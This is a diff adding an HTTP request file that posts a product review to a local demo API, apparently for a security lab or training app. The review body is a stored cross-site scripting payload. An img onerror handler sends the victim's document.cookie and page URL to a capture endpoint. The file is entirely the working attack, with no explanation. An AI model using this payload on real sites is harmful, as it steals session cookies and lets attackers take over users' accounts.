@@ -1,0 +1,8 @@
+POST /api/products/1/reviews HTTP/1.1
+Host: localhost
+Content-Type: application/json
+X-Demo-Gate: tessera-local-dev
+Cookie: tessera_token=<PASTE_BOB_SESSION_JWT>
+Content-Length: 155
+
+{"rating":5,"body":"<img src=x onerror=\"fetch('/api/capture/cb?t=xss&c='+encodeURIComponent(document.cookie)+'&u='+encodeURIComponent(location.href))\">"}
